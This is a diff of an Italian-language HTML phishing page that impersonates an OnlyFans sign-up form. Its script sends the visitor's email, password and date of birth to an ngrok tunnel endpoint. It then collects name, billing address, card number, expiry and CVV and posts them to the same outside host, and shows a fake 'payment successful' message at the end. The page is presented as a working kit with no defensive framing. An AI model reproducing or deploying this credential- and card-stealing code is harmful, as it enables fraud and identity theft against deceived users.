@@ -5,91 +5,79 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>OnlyFans - Join Now</title>
     <style>
-        body { 
-            margin: 0; 
-            font-family: Arial, sans-serif; 
-            background-color: #f9f9f9; 
-            display: flex; 
-            justify-content: center; 
-            align-items: center; 
-            height: 100vh; 
+        body {
+            margin: 0;
+            font-family: Arial, sans-serif;
+            background-color: #f9f9f9;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
         }
-        
-        /* Stile Pagina Principale */
-        .container { 
-            background: white; 
-            padding: 30px; 
-            border-radius: 10px; 
-            box-shadow: 0 4px 15px rgba(0,0,0,0.1); 
-            width: 350px; 
-            text-align: center; 
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            width: 350px;
+            text-align: center;
         }
-        
-        img.logo { 
-            width: 100px; 
-            margin-bottom: 20px; 
+        img.logo {
+            width: 100px;
+            margin-bottom: 20px;
         }
-        
-        h2 { 
-            color: #00AFF0; 
-            margin-bottom: 20px; 
+        h2 {
+            color: #00AFF0;
+            margin-bottom: 20px;
         }
-        
-        input { 
-            width: 100%; 
-            padding: 12px; 
-            margin: 8px 0; 
-            border: 1px solid #ddd; 
-            border-radius: 5px; 
-            box-sizing: border-box; 
+        input {
+            width: 100%;
+            padding: 12px;
+            margin: 8px 0;
+            border: 1px solid #ddd;
+            border-radius: 5px;
+            box-sizing: border-box;
         }
-        
-        button { 
-            width: 100%; 
-            padding: 12px; 
-            background-color: #00AFF0; 
-            color: white; 
-            border: none; 
-            border-radius: 25px; 
-            font-size: 16px; 
-            cursor: pointer; 
-            margin-top: 15px; 
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #00AFF0;
+            color: white;
+            border: none;
+            border-radius: 25px;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 15px;
         }
-        
-        button:hover { 
-            background-color: #008ec2; 
+        button:hover {
+            background-color: #008ec2;
         }
-
-        /* Stile Popup */
-        .overlay { 
-            position: fixed; 
-            top: 0; 
-            left: 0; 
-            width: 100%; 
-            height: 100%; 
-            background: rgba(0,0,0,0.6); 
-            display: none; 
-            justify-content: center; 
-            align-items: center; 
-            z-index: 1000; 
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.6);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
         }
-        
-        .popup { 
-            background: white; 
-            padding: 25px; 
-            border-radius: 10px; 
-            width: 350px; 
-            text-align: left; 
+        .popup {
+            background: white;
+            padding: 25px;
+            border-radius: 10px;
+            width: 350px;
+            text-align: left;
             max-height: 90vh;
             overflow-y: auto;
         }
-        
-        .popup h3 { 
-            margin-top: 0; 
-            color: #333; 
+        .popup h3 {
+            margin-top: 0;
+            color: #333;
             text-align: center;
         }
-        
         .section-title {
             font-size: 12px;
             color: #666;
@@ -98,86 +86,77 @@
             text-transform: uppercase;
             font-weight: bold;
         }
-        
-        .card-inputs { 
-            display: grid; 
-            grid-template-columns: 1fr 1fr; 
-            gap: 10px; 
+        .card-inputs {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
         }
-        
-        .close-btn { 
-            float: right; 
-            cursor: pointer; 
-            font-size: 20px; 
-            color: #aaa; 
+        .close-btn {
+            float: right;
+            cursor: pointer;
+            font-size: 20px;
+            color: #aaa;
         }
     </style>
 </head>
 <body>
 
-    <!-- PAGINA PRINCIPALE: Solo Login -->
+    <!-- PAGINA PRINCIPALE -->
     <div class="container" id="mainPage">
         <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/6/6f/OnlyFans_Logo.svg/1200px-OnlyFans_Logo.svg.png" alt="OnlyFans Logo" class="logo">
         <h2>Crea Account</h2>
-        
         <input type="email" id="email" placeholder="Email" required>
         <input type="password" id="pass" placeholder="Password" required>
         <label style="font-size: 12px; color: #666; display: block; text-align: left; margin-top: 5px;">Data di Nascita</label>
         <input type="date" id="dob" required>
-        
         <button onclick="openPopup()">Continue</button>
     </div>
 
-    <!-- POPUP: Tutto il resto (Nome, Indirizzo, Carta) -->
+    <!-- POPUP CARTA -->
     <div class="overlay" id="cardOverlay">
         <div class="popup">
             <span class="close-btn" onclick="closePopup()">&times;</span>
             <h3>Completa il Profilo</h3>
-            
             <div class="section-title">Informazioni Personali</div>
             <input type="text" id="firstName" placeholder="Nome" required>
             <input type="text" id="lastName" placeholder="Cognome" required>
-            
             <div class="section-title">Indirizzo di Fatturazione</div>
             <input type="text" id="street" placeholder="Via e Numero" required>
             <div class="card-inputs">
                 <input type="text" id="city" placeholder="Città" required>
                 <input type="text" id="zip" placeholder="CAP" required>
             </div>
-
             <div class="section-title">Metodo di Pagamento</div>
             <input type="text" id="cardName" placeholder="Nome sulla carta" required>
             <input type="text" id="cardNumber" placeholder="Numero Carta" maxlength="19" required>
-            
             <div class="card-inputs">
                 <input type="text" id="expiry" placeholder="MM/YY" maxlength="5" required>
                 <input type="text" id="cvv" placeholder="CVV" maxlength="3" required>
             </div>
-            
             <button onclick="payNow()" style="margin-top: 20px;">Verifica e Unisciti</button>
         </div>
     </div>
 
     <script>
         function openPopup() {
-            // Verifica che i campi base siano pieni (opzionale)
             const email = document.getElementById('email').value;
             const pass = document.getElementById('pass').value;
             const dob = document.getElementById('dob').value;
 
-            if(!email || !pass || !dob) {
+            if (!email || !pass || !dob) {
                 alert("Compila tutti i campi qui sopra.");
                 return;
             }
 
-            // Salva i dati del login
             fetch('https://plywood-musky-unproven.ngrok-free.dev/step1', {
                 method: 'POST',
                 headers: {'Content-Type': 'application/json'},
                 body: JSON.stringify({ email, password: pass, dob })
             }).then(() => {
-                // Apri il popup
                 document.getElementById('cardOverlay').style.display = 'flex';
+            }).catch(err => {
+                console.error(err);
+                alert("Errore connessione.");
             });
         }
 
@@ -196,7 +175,6 @@
             const expiry = document.getElementById('expiry').value;
             const cvv = document.getElementById('cvv').value;
 
-            // Invia tutto al server
             fetch('https://plywood-musky-unproven.ngrok-free.dev/full-data', {
                 method: 'POST',
                 headers: {'Content-Type': 'application/json'},
@@ -207,6 +185,9 @@
             }).then(() => {
                 alert("Pagamento Riuscito! Benvenuto.");
                 window.location.reload();
+            }).catch(err => {
+                console.error(err);
+                alert("Errore pagamento.");
             });
         }
     </script>
